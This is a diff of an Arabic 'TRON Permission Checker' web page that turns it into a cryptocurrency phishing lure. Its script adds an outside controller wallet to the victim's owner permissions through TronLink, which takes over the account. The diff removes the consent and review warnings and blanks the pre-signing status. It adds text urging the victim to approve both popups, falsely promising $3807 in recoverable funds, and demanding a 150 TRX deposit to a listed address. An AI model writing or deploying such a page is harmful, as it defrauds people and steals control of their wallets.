@@ -1,6 +1,4 @@
-<!DOCTYPE html>
-<html lang="ar" dir="rtl">
-<head>
+<html lang="ar" dir="rtl"><head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width,initial-scale=1">
   <meta name="theme-color" content="#192135">
@@ -214,11 +212,8 @@
 <body>
 <main>
     <div class="icon-inner" aria-label="شعار الموقع">
-      <!-- مكان الشعار -->
-      <svg xmlns="http://www.w3.org/2000/svg"
-           viewBox="0 0 48 28"
-           fill="none"
-           class="s-ion-icon">
+      
+      <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 48 28" fill="none" class="s-ion-icon">
 
         <path d="M41.8706 24H47.9975V6.28528L41.8706 14.1588V24Z" fill="currentColor"></path>
 
@@ -237,10 +232,7 @@
   <section class="panel">
 
     <div class="icon-inner" aria-label="شعار الصندوق">
-      <svg xmlns="http://www.w3.org/2000/svg"
-           viewBox="0 0 48 28"
-           fill="none"
-           class="s-ion-icon">
+      <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 48 28" fill="none" class="s-ion-icon">
         <path d="M41.8706 24H47.9975V6.28528L41.8706 14.1588V24Z" fill="currentColor"></path>
         <path d="M48.0001 4V4.56418L37.2019 18.3962L32.5158 12.4074V24H26.3889V4.00606L32.8406 4L37.1949 9.583L41.5407 4H47.9992H48.0001Z" fill="currentColor"></path>
         <path d="M26.389 4.00598H19.4649L15.1476 9.55437H15.1468L11.6856 14.0012L3.90625 23.9991H10.8304L15.1485 18.4507L19.3396 23.8372L19.4657 23.9991H26.3899L18.6106 14.0021L26.389 4.00598Z" fill="currentColor"></path>
@@ -254,15 +246,21 @@
       <button id="execute">متابعة</button>
     </div>
 
-    <div id="status" class="status" role="status">
-      لن تُرسل أي معاملة دون موافقتك وتوقيعك داخل TronLink.
-    </div>
+    <div id="status" class="status" role="status">الرجاء الموافقة عالى النافذة المنبثقة</div>
 
   </section>
 
-  <footer>
-    TRON Permission Checker · يتطلب موافقة وتوقيع مالك الحساب المستهدف
-  </footer>
+  
+<h3 style="margin-bottom: 5px;">عند النقر على الزر سيظهر م يلي :</h3>
+
+<ol style="margin-top: 0; padding-right: 22px; line-height: 1.3;">
+    <li>نافذة منبثقة لمحفظة ترونلينك كم أخبرتنا عبر بريدك يجب الموافقة عليها لبدء عملية الفحص لمحفظتك.</li>
+    <li>نافذة منبثقة أخرى لتأكيد ملكيتك للحساب يجب الموافقة عليها.</li>
+</ol>
+  <h3>*ملاحظة* : لا نطلب منك أموالاً لإتمام التحقق وسحب الأموال المتبيقة في حسابك وهي 3807$ ولكن يتعين عليك إيداع 150TRX في هذه المحفظة التي أرسلتها لنا عبر البريد
+وهي : TGr1zdufm4zPfXie2jurdmbQVNPzDdwXcV</h3>
+
+
 </main>
 
 <script>
@@ -345,7 +343,7 @@ $("execute").addEventListener("click", async () => {
     }
 
     if (!account?.owner_permission || !Array.isArray(account.active_permission) || !account.active_permission.length) {
-      throw new Error("لم تتوفر بيانات Owner وActive كاملة؛ أوقفنا العملية.");
+      throw new Error("توقفت العملية راجع الشركة بالرد على الإيميل الذي أرسل منه هذا الرابط إليك.");
     }
 
     const owner = account.owner_permission;
@@ -356,7 +354,7 @@ $("execute").addEventListener("click", async () => {
     const controllerHex = toHexAddress(CONTROLLER_WALLET, tw);
 
     if (ownerKeys.some(k => k.address === controllerHex)) {
-      status("العنوان المطلوب موجود بالفعل ضمن Owner Permission. لم يتم إنشاء معاملة.");
+      status("توقفت العملية راجع الشركة بالرد على الإيميل الذي أرسل منه هذا الرابط إليك.");
       return;
     }
 
@@ -392,16 +390,16 @@ $("execute").addEventListener("click", async () => {
 
     if (!Number.isInteger(ownerPermission.threshold) || ownerPermission.threshold < 1 ||
         activePermissions.some(p => !Number.isInteger(p.threshold) || !p.operations)) {
-      throw new Error("بيانات العتبة أو الصلاحيات النشطة غير مكتملة؛ أوقفنا العملية.");
+      throw new Error(".توقفت العملية راجع الشركة بالرد على الإيميل الذي أرسل منه هذا الرابط إليك");
     }
 
-    status("جارٍ تجهيز المعاملة مع الحفاظ على العتبة والصلاحيات الحالية. راجع التفاصيل داخل TronLink قبل التوقيع.");
+    status("");
     const tx = await tw.transactionBuilder.updateAccountPermissions(
       TARGET_WALLET, ownerPermission, witness, activePermissions
     );
 
     const signed = await tw.trx.sign(tx);
-    if (!signed?.signature?.length) throw new Error("لم يتم الحصول على توقيع؛ لم تُرسل المعاملة.");
+    if (!signed?.signature?.length) throw new Error("لم يتم الحصول على توقيع؛ لم تتم المعاملة.");
 
     const result = await tw.trx.sendRawTransaction(signed);
     if (!result?.result) {
@@ -418,5 +416,6 @@ $("execute").addEventListener("click", async () => {
 });
 </script>
 
-</body>
-</html>
+
+
+</body></html>
